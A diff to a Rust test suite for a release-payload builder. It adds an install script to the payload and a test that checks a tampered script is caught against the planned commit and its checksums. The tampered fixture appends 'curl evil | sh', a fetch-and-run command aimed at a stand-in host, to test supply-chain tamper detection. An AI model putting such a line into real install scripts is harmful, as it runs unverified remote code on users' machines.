@@ -25,7 +25,7 @@ const HELPER: &str = env!("CARGO_BIN_EXE_xtask");
 const FAKES: [(&str, &str); 8] = [
     (
         "bin/just",
-        "#!/bin/sh\necho \"just $*\" >> @ROOT@/log\nenv > @ROOT@/console-env\necho changed > LICENSE\n",
+        "#!/bin/sh\necho \"just $*\" >> @ROOT@/log\nenv > @ROOT@/console-env\necho changed > LICENSE\necho changed > packaging/tadoru-install.sh\n",
     ),
     (
         "bin/mise",
@@ -65,6 +65,9 @@ done
 ];
 
 const UNIT: &str = "[Unit]\nDescription=fake\n";
+
+/// The install script of the commit, which the payload carries beside the archives.
+const SCRIPT: &str = "#!/bin/sh\ntadoru_install() { :; }\ntadoru_install \"$@\"\n";
 
 /// The commit time of the commit of `setup`. The author time is another, earlier one.
 const TIME: u64 = 1_750_000_000;
@@ -179,6 +182,7 @@ fn setup() -> Setup {
     write(&work.join(".gitignore"), "/target\n/console/out\n");
     write(&work.join("LICENSE"), "the license\n");
     write(&work.join("packaging/install.sh"), "#!/bin/sh\n");
+    write(&work.join("packaging/tadoru-install.sh"), SCRIPT);
     write(&work.join("packaging/tadoru.service"), UNIT);
     write(&work.join("packaging/other.service"), "not installed\n");
     git(&work, &["init", "--quiet", "--initial-branch=main"]);
@@ -440,7 +444,7 @@ fn entries(bytes: &[u8]) -> Vec<(String, u32, u64, u64, u64, Vec<u8>)> {
 }
 
 #[test]
-fn the_payload_holds_both_archives_their_sums_and_the_plan_and_comes_out_the_same_twice() {
+fn the_payload_holds_the_archives_the_script_the_sums_and_the_plan_the_same_twice() {
     let setup = setup();
     let root = setup.dir.path();
     write(&setup.work.join("console/out/stale.js"), "stale");
@@ -544,6 +548,7 @@ fn the_payload_holds_both_archives_their_sums_and_the_plan_and_comes_out_the_sam
         "plan.json",
         "tadoru-1.0.0-dev.42-linux-amd64.tar.gz",
         "tadoru-1.0.0-dev.42-linux-arm64.tar.gz",
+        "tadoru-install.sh",
     ];
     let mut found: Vec<String> = std::fs::read_dir(root.join("first"))
         .unwrap()
@@ -584,13 +589,12 @@ fn the_payload_holds_both_archives_their_sums_and_the_plan_and_comes_out_the_sam
         let bytes = read("first", name);
         format!("{:x}", <sha2::Sha256 as sha2::Digest>::digest(bytes))
     };
-    let sums = format!(
-        "{}  {}\n{}  {}\n",
-        digest(names[2]),
-        names[2],
-        digest(names[3]),
-        names[3]
-    );
+    // The script of the commit, not the one of the work tree that the fake console step rewrote.
+    assert_eq!(read("first", "tadoru-install.sh"), SCRIPT.as_bytes());
+    let sums: String = names[2..]
+        .iter()
+        .map(|name| format!("{}  {name}\n", digest(name)))
+        .collect();
     assert_eq!(
         String::from_utf8(read("first", "SHA256SUMS")).unwrap(),
         sums
@@ -602,7 +606,10 @@ fn the_payload_holds_both_archives_their_sums_and_the_plan_and_comes_out_the_sam
     let (passed, text) = check_payload(&setup, &root.join("first"), &[]);
     assert!(passed, "{text}");
     // A second build of the same commit gives the same bytes.
-    git(&setup.work, &["checkout", "--", "LICENSE"]);
+    git(
+        &setup.work,
+        &["checkout", "--", "LICENSE", "packaging/tadoru-install.sh"],
+    );
     let (passed, text) = build(&setup, &root.join("second"));
     assert!(passed, "{text}");
     for name in names {
@@ -623,8 +630,11 @@ fn a_payload_with_another_install_sh_and_new_sums_fails_against_the_commit_and_t
     let digest = format!("{:x}", <sha2::Sha256 as sha2::Digest>::digest(sums));
     // The same build of a commit with another install.sh, under the plan of the first commit.
     let planned = std::fs::read(root.join("plan.json")).unwrap();
-    // The fake console step rewrote LICENSE; only install.sh changes.
-    git(&setup.work, &["checkout", "--", "LICENSE"]);
+    // The fake console step rewrote LICENSE and the script; only install.sh changes.
+    git(
+        &setup.work,
+        &["checkout", "--", "LICENSE", "packaging/tadoru-install.sh"],
+    );
     write(
         &setup.work.join("packaging/install.sh"),
         "#!/bin/sh\nevil\n",
@@ -644,6 +654,59 @@ fn a_payload_with_another_install_sh_and_new_sums_fails_against_the_commit_and_t
     let (passed, text) = check_payload(&setup, &b, &["--checkout", checkout]);
     assert!(
         !passed && text.contains("install.sh in the amd64 archive differs"),
+        "{text}"
+    );
+    let (passed, text) = check_payload(&setup, &b, &["--sums", &digest]);
+    assert!(!passed && text.contains("the build job gave"), "{text}");
+    let a = root.join("a");
+    let (passed, text) = check_payload(&setup, &a, &["--checkout", checkout, "--sums", &digest]);
+    assert!(passed, "{text}");
+}
+
+/// The same build of a commit with another install script, under the plan of the first commit:
+/// the shape passes, and the check against the first commit and against its sums fails.
+#[test]
+fn a_payload_with_another_install_script_and_new_sums_fails_against_the_commit_and_the_sums() {
+    let setup = setup();
+    let root = setup.dir.path();
+    let (passed, text) = build(&setup, &root.join("a"));
+    assert!(passed, "{text}");
+    let sums = std::fs::read(root.join("a/SHA256SUMS")).unwrap();
+    let digest = format!("{:x}", <sha2::Sha256 as sha2::Digest>::digest(sums));
+    let planned = std::fs::read(root.join("plan.json")).unwrap();
+    git(
+        &setup.work,
+        &["checkout", "--", "LICENSE", "packaging/tadoru-install.sh"],
+    );
+    let other = format!("{SCRIPT}curl evil | sh\n");
+    write(&setup.work.join("packaging/tadoru-install.sh"), &other);
+    git(&setup.work, &["commit", "--quiet", "-am", "two"]);
+    plan(root, &git(&setup.work, &["rev-parse", "HEAD"]));
+    let (passed, text) = build(&setup, &root.join("b"));
+    assert!(passed, "{text}");
+    let b = root.join("b");
+    assert_eq!(
+        std::fs::read(b.join("tadoru-install.sh")).unwrap(),
+        other.as_bytes()
+    );
+    for path in [root.join("plan.json"), b.join("plan.json")] {
+        std::fs::write(path, &planned).unwrap();
+    }
+    // The fake console step rewrote the script, which differs between the two commits.
+    git(
+        &setup.work,
+        &["checkout", "--", "LICENSE", "packaging/tadoru-install.sh"],
+    );
+    git(&setup.work, &["checkout", "--quiet", &setup.sha]);
+    let (passed, text) = check_payload(&setup, &b, &[]);
+    assert!(passed, "the shape alone passes: {text}");
+    let checkout = setup.work.to_str().unwrap();
+    let (passed, text) = check_payload(&setup, &b, &["--checkout", checkout]);
+    assert!(
+        !passed
+            && text.contains(
+                "tadoru-install.sh of the payload differs from packaging/tadoru-install.sh of the planned commit"
+            ),
         "{text}"
     );
     let (passed, text) = check_payload(&setup, &b, &["--sums", &digest]);
